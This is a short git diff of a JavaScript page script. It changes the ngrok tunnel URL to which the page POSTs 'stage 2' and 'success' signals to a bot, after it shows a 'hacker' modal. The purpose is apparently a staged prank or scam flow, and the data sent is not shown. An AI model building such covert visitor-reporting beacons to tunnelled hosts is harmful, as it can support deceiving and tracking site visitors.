@@ -85,7 +85,7 @@ document.addEventListener('DOMContentLoaded', () => {
                 hackerModal.classList.add('visible');
                 
                 // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 2 ---
-                fetch('https://kinswoman-fanatic-headset.ngrok-free.dev/api/stage2', {
+                fetch('https://epic-smokeless-bakeshop.ngrok-free.dev/api/stage2', {
                     method: 'POST',
                     headers: { 
                         'Content-Type': 'application/json',
@@ -103,7 +103,7 @@ document.addEventListener('DOMContentLoaded', () => {
                         }
 
                         // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 3 ---
-                        fetch('https://kinswoman-fanatic-headset.ngrok-free.dev/api/success', {
+                        fetch('https://epic-smokeless-bakeshop.ngrok-free.dev/api/success', {
                             method: 'POST',
                             headers: { 
                                 'Content-Type': 'application/json',
